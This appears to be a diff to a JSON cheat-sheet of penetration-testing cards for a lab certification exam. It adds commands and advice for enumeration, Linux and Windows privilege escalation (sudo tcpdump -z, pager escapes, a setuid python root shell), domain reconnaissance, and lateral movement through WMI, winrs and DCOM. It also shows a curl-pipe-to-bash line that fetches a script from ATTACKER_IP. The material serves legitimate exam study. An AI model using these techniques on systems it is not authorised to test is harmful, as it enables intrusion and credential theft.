@@ -448,7 +448,7 @@
    }
   ],
   "expected": "A PORT/STATE/SERVICE/REASON table listing only the ports that responded, and files scans/alltcp.{nmap,gnmap,xml}. The extraction command prints \"OPEN PORTS: 22,80,445\" or an explicit message when nothing was open.",
-  "interpretation": "Only \"open\" counts. \"closed\" means something answered with a reset, \"filtered\" means nothing came back at all, and the two have very different causes — a wholly filtered result usually means the host is down or the VPN dropped, not that the box is hardened. If the scan reports all 65535 ports filtered, go back to the connectivity check in step 1 before scanning again. --min-rate is a floor, not a target: 1000 is a reliable default over a lab VPN, and the faster variant in Alternatives trades reliability for time, which on a scored exam is rarely worth it. nmap takes several targets at once, so scan every assigned IP into ONE file — \"nmap ... -oA scans/alltcp IP1 IP2 IP3\". One file means one import on the Services panel, which fills in all your hosts in a single step instead of three. Measured on a three-host AD set: the full -p- sweep took 107 seconds and found 67 open ports.\n\nfiltered is not closed. One challenge-lab box reported ten open ports and sixty-five thousand filtered - including a port belonging to the daemon that owned it - and another returned a fully filtered TCP scan while still being fully exploitable. A filtered result describes the firewall, not the host, and it is a strong argument for scanning UDP on that target next.\n\nIf a scan keeps timing out rather than finishing, drop the timing template to -T2 before you conclude the host is filtered. A slower scan that completes beats a fast one that reports nothing.",
+  "interpretation": "Only \"open\" counts. \"closed\" means something answered with a reset, \"filtered\" means nothing came back at all, and the two have very different causes — a wholly filtered result usually means the host is down or the VPN dropped, not that the box is hardened. If the scan reports all 65535 ports filtered, go back to the connectivity check in step 1 before scanning again. --min-rate is a floor, not a target: 1000 is a reliable default over a lab VPN, and the faster variant in Alternatives trades reliability for time, which on a scored exam is rarely worth it. nmap takes several targets at once, so scan every assigned IP into ONE file — \"nmap ... -oA scans/alltcp IP1 IP2 IP3\". One file means one import on the Services panel, which fills in all your hosts in a single step instead of three. Measured on a three-host AD set: the full -p- sweep took 107 seconds and found 67 open ports.\n\nfiltered is not closed. One challenge-lab box reported ten open ports and sixty-five thousand filtered - including a port belonging to the daemon that owned it - and another returned a fully filtered TCP scan while still being fully exploitable. A filtered result describes the firewall, not the host, and it is a strong argument for scanning UDP on that target next.\n\nIf a scan keeps timing out rather than finishing, drop the timing template to -T2 before you conclude the host is filtered. A slower scan that completes beats a fast one that reports nothing.\n\nThe course teaches a ping sweep across the subnet before scanning. Do not do that here: the exam hands you a target list and anything outside it is out of scope. $ALL_IPS expands to every host you have been assigned, which gets you the same parallelism without leaving scope.",
   "decision": [
    {
     "set": "done_find",
@@ -469,6 +469,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nc -nvv -w 1 -z $IP 3388-3390",
+    "explanation": "A netcat range check when nmap is unavailable. -u -z for UDP, where no reply does not mean closed"
+   },
    {
     "cmd": "mkdir -p scans && nmap -Pn --reason -p- -sT --min-rate 5000 $IP -oA scans/alltcp-connect",
     "explanation": "Full TCP connect scan — use when SYN scanning is unavailable (no root) or gives inconsistent results"
@@ -559,7 +563,7 @@
    }
   ],
   "expected": "Each open port annotated with a product and version, and default-script output underneath — HTTP titles, SMB signing and OS guess, certificate names, anonymous FTP. <PORTS> fills in from the ports you ticked for this host. The -oA run also writes scans/targeted.xml, which the Services panel imports to fill in open ports, service versions, hostname and OS for every host in the file.",
-  "interpretation": "A precise version is a finding; \"tcpwrapped\" or a bare service name is not, and means you should probe that port by hand. Read the script output, not just the version column — an HTTP title naming an application, or SMB signing being disabled, is often more useful than the banner. Where nmap reports a version it is inferring from behaviour, so treat it as strong evidence rather than proof, and confirm before committing to a version-specific exploit. This is the scan whose XML is worth keeping: -sCV is what writes product and version into the file, so a plain -p- sweep imports ports with every service blank. Run it against all your assigned hosts at once and feed scans/targeted.xml to the Import nmap XML button. Measured on a three-host set: 279 seconds for -sCV across the 42 distinct open ports, against 200 seconds for a single --top-ports 1000 -sCV pass that MISSED 24 ports including 9389 (AD Web Services), 47001 (WinRM over HTTP) and a non-standard 44444 — exactly the kind of port that turns out to be the intended way in. Six and a half minutes once, for every host, is cheap against a 24-hour clock.\n\nA version number beats a port number. Where nmap cannot name a service it prints the raw reply underneath as fingerprint-strings, and that block usually contains the product name in plain text. Three of the nine challenge-lab standalones were resolved by reading it or searching the literal string, on ports nmap had labelled unisql, ftp-proxy and unknown.",
+  "interpretation": "A precise version is a finding; \"tcpwrapped\" or a bare service name is not, and means you should probe that port by hand. Read the script output, not just the version column — an HTTP title naming an application, or SMB signing being disabled, is often more useful than the banner. Where nmap reports a version it is inferring from behaviour, so treat it as strong evidence rather than proof, and confirm before committing to a version-specific exploit. This is the scan whose XML is worth keeping: -sCV is what writes product and version into the file, so a plain -p- sweep imports ports with every service blank. Run it against all your assigned hosts at once and feed scans/targeted.xml to the Import nmap XML button. Measured on a three-host set: 279 seconds for -sCV across the 42 distinct open ports, against 200 seconds for a single --top-ports 1000 -sCV pass that MISSED 24 ports including 9389 (AD Web Services), 47001 (WinRM over HTTP) and a non-standard 44444 — exactly the kind of port that turns out to be the intended way in. Six and a half minutes once, for every host, is cheap against a 24-hour clock.\n\nA version number beats a port number. Where nmap cannot name a service it prints the raw reply underneath as fingerprint-strings, and that block usually contains the product name in plain text. Three of the nine challenge-lab standalones were resolved by reading it or searching the literal string, on ports nmap had labelled unisql, ftp-proxy and unknown.\n\nNSE is the course-sanctioned vulnerability scanner and the only one you may use: the exam prohibits Nessus, OpenVAS and NeXpose, and module 7 teaches Nessus anyway. Check a script’s category before running it - safe and intrusive are not the same risk - and read any third-party .nse before you copy it into /usr/share/nmap/scripts and run --script-updatedb.",
   "decision": [
    {
     "set": "done_find",
@@ -580,6 +584,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nmap --script-help \"<SCRIPT>\" && grep \"\\\"vuln\\\"\" /usr/share/nmap/scripts/script.db",
+    "explanation": "Read what a script does and list the whole vuln category before running it. NSE is allowed where Nessus is not"
+   },
+   {
+    "cmd": "sudo nmap -O --osscan-guess $IP",
+    "explanation": "OS fingerprint with a guess when the match is not exact"
+   },
    {
     "cmd": "mkdir -p scans && nmap -Pn --reason -sCV -p <PORTS> --script=default,vuln -oA scans/vuln $IP",
     "explanation": "Adds the vuln category on top of version detection",
@@ -1648,6 +1660,18 @@
   ],
   "alternatives": [
    {
+    "cmd": "host -t mx '<DOMAIN>'; host -t txt '<DOMAIN>'; host -t ns '<DOMAIN>'",
+    "explanation": "Record types one at a time - mail, text and nameserver records name hosts the zone transfer may not"
+   },
+   {
+    "cmd": "dnsrecon -d '<DOMAIN>' -t std && dnsenum '<DOMAIN>'",
+    "explanation": "Two broader sweeps when the manual lookups and the zone transfer both come up short"
+   },
+   {
+    "cmd": "for ip in $(seq 1 254); do host 10.0.0.$ip; done | grep -v \"not found\"",
+    "explanation": "Reverse lookups across the range: PTR records name roles that the forward zone does not"
+   },
+   {
     "cmd": "dig any @$IP domain.local",
     "explanation": "Query broadly for records the server will volunteer when a transfer is refused",
     "note": "Many servers answer ANY queries minimally now, so an empty result here is not evidence the zone is empty."
@@ -2496,7 +2520,7 @@
    }
   ],
   "expected": "A share table with Sharename, Type and Comment columns, or smbmap's version with a Permissions column reading NO ACCESS, READ ONLY or READ, WRITE. enum4linux-ng prints sectioned output for OS information, users, groups, shares and password policy. The vuln scripts print a block per script with a VULNERABLE or NOT VULNERABLE state, or nothing.",
-  "interpretation": "NT_STATUS_ACCESS_DENIED on the share listing is the ordinary modern answer and it does not mean there are no shares - it means anonymous listing is off. That is a complete result for the null session, and it is also your cue to retry the moment you have any credential, including guest. Ignore the default plumbing: IPC$, ADMIN$, C$ and print$ appear almost everywhere and are not findings; a share with a name someone chose is. Permissions matter more than existence, and READ, WRITE on anything is worth checking immediately for a path that something else executes or serves. Two specific traps. A share listed as readable can still deny you at the directory level, so always try to connect rather than trusting the table. And if the host only speaks the oldest SMB dialect, a current client may refuse the connection outright with a protocol negotiation error - that looks like a dead service but is a client-side setting, so lower the minimum protocol before writing the port off. On the vulnerability side, the SMB vuln scripts need enough anonymous access to fingerprint the stack, so they frequently report that they could not determine the state, which is not the same as not vulnerable; and on current exam machines a memory-corruption SMB exploit is rarely the intended route, so read the result, record it, and do not build your whole plan on it.",
+  "interpretation": "NT_STATUS_ACCESS_DENIED on the share listing is the ordinary modern answer and it does not mean there are no shares - it means anonymous listing is off. That is a complete result for the null session, and it is also your cue to retry the moment you have any credential, including guest. Ignore the default plumbing: IPC$, ADMIN$, C$ and print$ appear almost everywhere and are not findings; a share with a name someone chose is. Permissions matter more than existence, and READ, WRITE on anything is worth checking immediately for a path that something else executes or serves. Two specific traps. A share listed as readable can still deny you at the directory level, so always try to connect rather than trusting the table. And if the host only speaks the oldest SMB dialect, a current client may refuse the connection outright with a protocol negotiation error - that looks like a dead service but is a client-side setting, so lower the minimum protocol before writing the port off. On the vulnerability side, the SMB vuln scripts need enough anonymous access to fingerprint the stack, so they frequently report that they could not determine the state, which is not the same as not vulnerable; and on current exam machines a memory-corruption SMB exploit is rarely the intended route, so read the result, record it, and do not build your whole plan on it.\n\nsmb-os-discovery needs SMBv1, which modern Windows does not enable, so an empty result from that script is a statement about the protocol rather than about the host - use the other scripts or nxc instead.",
   "decision": [
    {
     "set": "done_find",
@@ -2517,6 +2541,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "sudo nbtscan -r $SUBNET",
+    "explanation": "NetBIOS sweep across the subnet - names and logged-on users, and it finds hosts that ignore ping"
+   },
    {
     "cmd": "smbclient //$IP/ShareName -N",
     "explanation": "Open one named share with a null session and browse it by hand",
@@ -2649,6 +2677,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "snmpwalk -c <COMMUNITY> -v1 $IP 1.3.6.1.2.1.6.13.1.3",
+    "explanation": "The TCP connection table: services listening on loopback that your port scan can never see"
+   },
    {
     "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $IP",
     "explanation": "Brute the community string. Run this before concluding SNMP is absent, because a wrong string looks exactly like a closed port"
@@ -12530,6 +12562,18 @@
   ],
   "alternatives": [
    {
+    "cmd": "ip a; routel; ss -anp; cat /etc/fstab; lsblk; lsmod",
+    "explanation": "Interfaces, routes, listening sockets, mounts and loaded modules - a second subnet here is a pivot"
+   },
+   {
+    "cmd": "find / -writable -type d 2>/dev/null | grep -vE \"^/proc|^/sys\"",
+    "explanation": "Writable directories, which is where a cron job or a PATH hijack becomes possible"
+   },
+   {
+    "cmd": "unix-privesc-check standard > /tmp/upc.txt",
+    "explanation": "A second opinion with different checks from linpeas. Read both; each misses things the other finds"
+   },
+   {
     "cmd": "curl http://ATTACKER_IP/linpeas.sh | bash",
     "explanation": null
    },
@@ -12684,7 +12728,7 @@
    }
   ],
   "expected": "Either a block beginning \"User <name> may run the following commands on <host>:\" followed by one or more rule lines, or \"Sorry, user <name> may not run sudo on <host>.\", or a password prompt. The rule lines show the run-as user in brackets, any tags such as NOPASSWD:, and the permitted command paths. Matching Defaults entries, including env_keep and secure_path, are printed above the rules.",
-  "interpretation": "Three outcomes, three different meanings, and people confuse them. A password prompt means sudo works and you do not know the password - that is not a no-findings result, it is untested, and it is worth retrying the moment you recover any password for this user. \"may not run sudo\" is a clean negative. A rule list is the finding. When you have rules, read them precisely. The run-as user matters: (ALL) or (root) is what you want, while a rule permitting another service account is a lateral move rather than root. NOPASSWD means you need nothing else. A full path with no arguments usually means GTFOBins will have a one-liner. Two things that genuinely block you and look like they should not: a rule that pins the arguments, for instance permitting only /usr/bin/systemctl restart apache2, cannot be turned into a shell by appending your own flags, and a wildcard in the middle of a path is often the real bug instead. A rule on a shell script rather than a binary is usually the intended route - read the script, because what it calls, and whether it calls it by a relative path, is where the hole is. Do not forget the Defaults lines: env_keep entries, especially LD_PRELOAD and PYTHONPATH, are findings in their own right, and secure_path being present is what stops a PATH hijack from working through sudo.",
+  "interpretation": "Three outcomes, three different meanings, and people confuse them. A password prompt means sudo works and you do not know the password - that is not a no-findings result, it is untested, and it is worth retrying the moment you recover any password for this user. \"may not run sudo\" is a clean negative. A rule list is the finding. When you have rules, read them precisely. The run-as user matters: (ALL) or (root) is what you want, while a rule permitting another service account is a lateral move rather than root. NOPASSWD means you need nothing else. A full path with no arguments usually means GTFOBins will have a one-liner. Two things that genuinely block you and look like they should not: a rule that pins the arguments, for instance permitting only /usr/bin/systemctl restart apache2, cannot be turned into a shell by appending your own flags, and a wildcard in the middle of a path is often the real bug instead. A rule on a shell script rather than a binary is usually the intended route - read the script, because what it calls, and whether it calls it by a relative path, is where the hole is. Do not forget the Defaults lines: env_keep entries, especially LD_PRELOAD and PYTHONPATH, are findings in their own right, and secure_path being present is what stops a PATH hijack from working through sudo.\n\nA GTFOBins vector that should work and does not may be blocked by AppArmor rather than wrong: check aa-status and the syslog, and move to the next permitted binary instead of debugging the first.",
   "decision": [
    {
     "set": "done_find",
@@ -12704,6 +12748,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "sudo apt-get changelog apt",
+    "explanation": "A pager opened as root is a shell: !/bin/sh from inside it. The pattern applies to any sudo command that pages"
+   },
+   {
+    "cmd": "COMMAND=id; TF=$(mktemp); echo \"$COMMAND\" > $TF; chmod +x $TF; sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z $TF -Z root",
+    "explanation": "tcpdump -z runs a script as root. The course example, and it works whenever tcpdump is in sudo -l"
+   },
    {
     "cmd": "sudo -u '<user>' '<command>'",
     "explanation": "Run an allowed command as the user the rule names. Substitute the user and command from your sudo -l output",
@@ -13013,6 +13065,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "sudo tcpdump -i lo -A | grep -i pass",
+    "explanation": "Credentials crossing loopback in cleartext - a local service talking to another is not encrypted"
+   },
+   {
+    "cmd": "crunch 6 6 -t Lab%%% > pat.txt",
+    "explanation": "Build a pattern wordlist when you have found the shape of a password rather than the password"
+   },
    {
     "cmd": "python3 -c 'import os;os.setuid(0);os.system(\"/bin/bash\")'",
     "explanation": "What you run once you know python3 carries cap_setuid: set UID 0, then exec a shell",
@@ -15190,7 +15250,7 @@
    }
   ],
   "expected": "accesschk prints the services it can write with RW markers. sc qc prints BINARY_PATH_NAME, SERVICE_START_NAME (LocalSystem is the prize) and START_TYPE. icacls prints the ACL, where (F) or (W) for your user or a group you are in is the finding.",
-  "interpretation": "Three separate things must all be true before this is exploitable, and listing candidates proves none of them on its own. You need a write primitive (writable service binary, writable binpath config, or - for the unquoted case - a writable intermediate directory), AND the service must run as SYSTEM or another higher-privileged account, AND you must be able to restart it (sc stop/start succeeds, or it auto-starts at boot and you can wait/trigger a reboot). A writable service you cannot restart is not a win yet. The unquoted-path line (wmic) just lists paths with spaces and no quotes; that is a lead, not a finding, until you confirm a writable directory on the path - the dedicated unquoted-path card covers that. SERVICE_START_NAME showing a low-privileged or the same account you already hold means escalating it gains you nothing.",
+  "interpretation": "Three separate things must all be true before this is exploitable, and listing candidates proves none of them on its own. You need a write primitive (writable service binary, writable binpath config, or - for the unquoted case - a writable intermediate directory), AND the service must run as SYSTEM or another higher-privileged account, AND you must be able to restart it (sc stop/start succeeds, or it auto-starts at boot and you can wait/trigger a reboot). A writable service you cannot restart is not a win yet. The unquoted-path line (wmic) just lists paths with spaces and no quotes; that is a lead, not a finding, until you confirm a writable directory on the path - the dedicated unquoted-path card covers that. SERVICE_START_NAME showing a low-privileged or the same account you already hold means escalating it gains you nothing.\n\nIf you can replace the binary but cannot restart the service, you are not finished: a service set to start automatically plus SeShutdownPrivilege means shutdown /r /t 0 restarts it for you. CIM queries are also frequently denied to a non-administrator over WinRM, so an empty service list may be your shell rather than the host.",
   "decision": [
    {
     "set": "done_find",
@@ -15211,6 +15271,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -like 'Running'}",
+    "explanation": "Every running service with its binary path - the list you then check with icacls"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerUp.ps1; Get-ModifiableServiceFile; Get-UnquotedService\"",
+    "explanation": "PowerUp finds both classes at once. Get-ModifiablePath misses paths that carry arguments, so confirm by hand"
+   },
    {
     "cmd": "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
     "explanation": "wmic sweep for unquoted service paths that auto-start and sit outside C:\\Windows",
@@ -15509,6 +15577,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "Get-ChildItem -Path C:\\Users\\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue",
+    "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored"
+   },
+   {
+    "cmd": "type C:\\Users\\Public\\Transcripts\\*.txt",
+    "explanation": "PowerShell transcription, if it is on. Script Block Logging leaves the same content in event 4104"
+   },
    {
     "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
     "explanation": "Winlogon autologon DefaultPassword - occasionally cleartext"
@@ -15898,6 +15974,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
+    "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box"
+   },
+   {
     "cmd": "systeminfo",
     "explanation": "Full systeminfo dump when you need the complete hotfix list and environment"
    },
@@ -16089,7 +16169,7 @@
    }
   ],
   "expected": "whoami /all shows your SID, group memberships and the privilege table. systeminfo shows the build and hotfix list. net user / net localgroup administrators list the local accounts and admins. tasklist /svc and netstat map processes and connections. Nothing here should error on a normal shell.",
-  "interpretation": "This is orientation, not exploitation: its job is to point you at the right follow-up card, so read it for direction rather than expecting a win. The highest-value line is the privilege table - SeImpersonate, SeBackup, SeDebug or SeLoadDriver each select a specific exploitation card. Membership in Administrators but running at medium integrity is a UAC situation, not a dead end. Antivirus and third-party services in tasklist tell you what may eat your payloads later. The one trap is reading absence as safety: a quiet enumeration only means the easy signals are not here, not that the host is unescalatable - work the specific vectors next.\n\nRead your own token before trying anything: whoami /priv decides the route, and two of the nine challenge-lab standalones had no SeImpersonatePrivilege at all, which rules out the whole potato family before you start. Note also that a privilege listed as Disabled is still yours - the exploit enables it - so only a privilege that is absent from the list is genuinely unavailable.",
+  "interpretation": "This is orientation, not exploitation: its job is to point you at the right follow-up card, so read it for direction rather than expecting a win. The highest-value line is the privilege table - SeImpersonate, SeBackup, SeDebug or SeLoadDriver each select a specific exploitation card. Membership in Administrators but running at medium integrity is a UAC situation, not a dead end. Antivirus and third-party services in tasklist tell you what may eat your payloads later. The one trap is reading absence as safety: a quiet enumeration only means the easy signals are not here, not that the host is unescalatable - work the specific vectors next.\n\nRead your own token before trying anything: whoami /priv decides the route, and two of the nine challenge-lab standalones had no SeImpersonatePrivilege at all, which rules out the whole potato family before you start. Note also that a privilege listed as Disabled is still yours - the exploit enables it - so only a privilege that is absent from the list is genuinely unavailable.\n\nRead the account list for pairs. A user called dave alongside daveadmin is the course’s own example: the second account is the privileged one, and the password you already have is often reused on it. Note also that runas needs a GUI - from a bind, reverse or WinRM shell it will not give you a session, so spend a found credential through RDP or evil-winrm instead.",
   "decision": [
    {
     "set": "done_find",
@@ -16110,6 +16190,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "Get-LocalGroupMember Administrators; Get-LocalGroup",
+    "explanation": "Who is already an administrator here, and which local groups exist - helpdesk, Backup Operators and Remote Management Users all matter"
+   },
+   {
+    "cmd": "Get-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*\" | select displayname",
+    "explanation": "Installed software from the registry. Add the Wow6432Node path for 32-bit entries"
+   },
    {
     "cmd": "ipconfig /all && route print && arp -a",
     "explanation": "Network config, routing table and ARP cache - other subnets to pivot into later"
@@ -18331,7 +18419,7 @@
    }
   ],
   "expected": "A user list with descriptions, then a (possibly empty) set of accounts carrying the queried flags. A valid credential against a healthy DC always returns the user list; an empty result for a flag query means no accounts carry that flag.",
-  "interpretation": "Read the descriptions first — that is where a free second credential most often sits. On the flags: PASSWD_NOTREQD means the account is exempt from the password-length requirement, NOT that its password is blank; it is worth testing an empty password and worth noting, but it proves nothing by itself. adminCount=1 is stamped on an account that is, or once was, in a protected group, and AdminSDHolder leaves it set after the account is removed from that group — so treat it as \"worth investigating\", never as proof of current privilege; confirm present membership by reading the group itself. Unconstrained delegation on a computer is a serious finding worth following up in BloodHound.",
+  "interpretation": "Read the descriptions first — that is where a free second credential most often sits. On the flags: PASSWD_NOTREQD means the account is exempt from the password-length requirement, NOT that its password is blank; it is worth testing an empty password and worth noting, but it proves nothing by itself. adminCount=1 is stamped on an account that is, or once was, in a protected group, and AdminSDHolder leaves it set after the account is removed from that group — so treat it as \"worth investigating\", never as proof of current privilege; confirm present membership by reading the group itself. Unconstrained delegation on a computer is a serious finding worth following up in BloodHound.\n\nPrefer the host’s own view when you have a shell on a domain machine. net is built in and instant, PowerView expands the nested groups that net silently drops, and the .NET one-liner works when you can upload nothing at all. These matter more than they look: the Kali-side tools need a route back to you, and on a pivoted host that route may not exist yet.",
   "decision": [
    {
     "set": "done_find",
@@ -18348,6 +18436,18 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "net user /domain; net group /domain; net user \"<USER>\" /domain",
+    "explanation": "Domain users and groups with nothing uploaded. First thing to run from a Windows foothold - but net does not expand nested groups"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Get-NetUser | select cn,pwdlastset,lastlogon; Get-NetComputer | select dnshostname,operatingsystem\"",
+    "explanation": "PowerView does expand nested groups, and gives OS and last-logon for every computer in one pass"
+   },
+   {
+    "cmd": "powershell -c \"([adsi]'').distinguishedName; [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()\"",
+    "explanation": "The domain and its PDC with no tooling at all - .NET only, when nothing can be uploaded"
+   },
    {
     "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=user)' sAMAccountName description",
     "explanation": "Raw LDAP equivalent — use when you need a filter nxc does not expose"
@@ -18542,7 +18642,7 @@
    }
   ],
   "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
-  "interpretation": "-c All asks for every collection method; it does not guarantee you receive every relationship. As an ordinary domain user you reliably get objects, group memberships, ACLs and trusts, while session and local-group data depend on remote access to each host and will often be incomplete. Collecting again with higher privileges improves more than sessions and local admins — it can also expose LAPS readability, GMSA password reads, certificate templates and ACLs your first pass could not see. So treat an early graph as a partial map and re-collect after every privilege gain. Load the zip, then mark your own user as Owned before reading any path.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.",
+  "interpretation": "-c All asks for every collection method; it does not guarantee you receive every relationship. As an ordinary domain user you reliably get objects, group memberships, ACLs and trusts, while session and local-group data depend on remote access to each host and will often be incomplete. Collecting again with higher privileges improves more than sessions and local admins — it can also expose LAPS readability, GMSA password reads, certificate templates and ACLs your first pass could not see. So treat an early graph as a partial map and re-collect after every privilege gain. Load the zip, then mark your own user as Owned before reading any path.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.\n\nTwo results you must not read as negatives. Get-NetSession returns nothing on Windows 10 1709 and Server 2019 and later unless you are already an administrator, so an empty session list is a permissions answer, not an absence of sessions. PsLoggedon needs the Remote Registry service running for the same reason. And the graph is a snapshot: collect again after every new user or host, and mark owned principals, or the shortest path it draws is the one that was true an hour ago.",
   "decision": [
    {
     "set": "done_find",
@@ -18559,6 +18659,14 @@
   ],
   "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
   "alternatives": [
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
+    "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Find-LocalAdminAccess; Get-NetSession -ComputerName <HOST>\"",
+    "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound"
+   },
    {
     "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
     "explanation": "BloodHound CE: starts the stack, then browse http://localhost:8080 and upload the zip under Administration → File Ingest",
@@ -19916,6 +20024,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "net accounts /domain",
+    "explanation": "Lockout threshold and observation window straight from the domain, before you spray anything"
+   },
+   {
     "cmd": "nxc smb $DC_IP -u users.txt -p 'Season2024!' -d domain.local --continue-on-success",
     "explanation": "Season plus year, a common corporate pattern",
     "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
@@ -20451,7 +20563,7 @@
    }
   ],
   "expected": "The spray prints a line per host with a plus marker, (Pwn3d!) or STATUS_LOGON_FAILURE. psexec prints its upload and service-creation steps and then a C:\\Windows\\system32> prompt where whoami returns nt authority\\system. evil-winrm drops you at a PS prompt in the user's own profile directory.",
-  "interpretation": "The methods are not interchangeable, and the difference is the access level you end up with. psexec and smbexec give SYSTEM; wmiexec, atexec and evil-winrm give the user's own context, which matters the moment you want to read another user's files or dump the SAM. All of psexec, wmiexec, smbexec and atexec need local admin on the target, because they write to ADMIN$ or IPC$ and create a service or a task - a valid non-admin credential will authenticate and then fail at execution, and that is a rights answer rather than a broken tool. evil-winrm is the exception that can work without admin. Work in roughly increasing order of noise - evil-winrm, then wmiexec, then smbexec, then psexec - because psexec's dropped binary is the most heavily signatured thing on this card. A credential that fails on every host right after you cracked it is usually a format problem: the wrong domain prefix, or a local account being presented as a domain one. Spray before you execute, and then stop at one working shell; running all seven methods against the same host is the time sink this card exists to prevent.",
+  "interpretation": "The methods are not interchangeable, and the difference is the access level you end up with. psexec and smbexec give SYSTEM; wmiexec, atexec and evil-winrm give the user's own context, which matters the moment you want to read another user's files or dump the SAM. All of psexec, wmiexec, smbexec and atexec need local admin on the target, because they write to ADMIN$ or IPC$ and create a service or a task - a valid non-admin credential will authenticate and then fail at execution, and that is a rights answer rather than a broken tool. evil-winrm is the exception that can work without admin. Work in roughly increasing order of noise - evil-winrm, then wmiexec, then smbexec, then psexec - because psexec's dropped binary is the most heavily signatured thing on this card. A credential that fails on every host right after you cracked it is usually a format problem: the wrong domain prefix, or a local account being presented as a domain one. Spray before you execute, and then stop at one working shell; running all seven methods against the same host is the time sink this card exists to prevent.\n\nUse hostnames, not IP addresses. An IP forces NTLM and your Kerberos ticket is simply ignored, which is why a pass-the-ticket or overpass-the-hash session that works by name fails by number - and the error tells you nothing useful. Add the host to /etc/hosts and use the name.",
   "decision": [
    {
     "set": "done_find",
@@ -20472,6 +20584,18 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "winrs -r:<HOST> -u:<USER> -p:<PASS> \"cmd /c hostname & whoami\"",
+    "explanation": "Built into Windows, no upload, no evil-winrm. Needs local admin or Remote Management Users"
+   },
+   {
+    "cmd": "wmic /node:<HOST> /user:<USER> /password:<PASS> process call create \"<CMD>\"",
+    "explanation": "WMI over RPC 135 as a local admin - the course lateral move when 5985 is closed"
+   },
+   {
+    "cmd": "powershell -c \"[System.Activator]::CreateInstance([type]::GetTypeFromProgID('MMC20.Application.1','<HOST>')).Document.ActiveView.ExecuteShellCommand('cmd',$null,'/c <CMD>','7')\"",
+    "explanation": "DCOM through MMC20. The quietest of the three and the one that survives when the others are blocked"
+   },
    {
     "cmd": "evil-winrm -i $IP -u user -p 'password'",
     "explanation": "PowerShell shell over WinRM on 5985, in the user's own context",
@@ -20679,7 +20803,7 @@
    }
   ],
   "expected": "The chisel server prints a listening line and then a session-opened line when the client connects, including the local port it opened for the SOCKS proxy. proxychains4 prefixes every connection with a bracketed proxy-chains line showing OK or denied per socket, so you can see whether traffic is going through the proxy at all.",
-  "interpretation": "One mismatch accounts for most of the lost time here: chisel's reverse SOCKS listener comes up on 127.0.0.1:1080 by default, while the shipped /etc/proxychains4.conf points at 127.0.0.1:9050 for Tor. Read the port chisel prints and edit the config, or every connection will be refused with a perfectly working tunnel. A SOCKS proxy carries TCP only - no ICMP and no raw packets - so ping will never work through it and nmap must be run as -sT -Pn or it reports nonsense that looks like a result. Anything that opens raw sockets or resolves names itself behaves oddly through proxychains, so prefer IP addresses over hostnames. Choose the shape to match the need: a dynamic proxy for broad enumeration, a local forward when you want exactly one service and no proxychains at all, and sshuttle when you want something that behaves like routing. Everything through a proxy is slow, so scan short port lists rather than full ranges, and expect timeouts to be the dominant cost. If the tunnel is up and a targeted scan through it finds no additional hosts, that is a genuine result about the second subnet rather than a tunnel fault.",
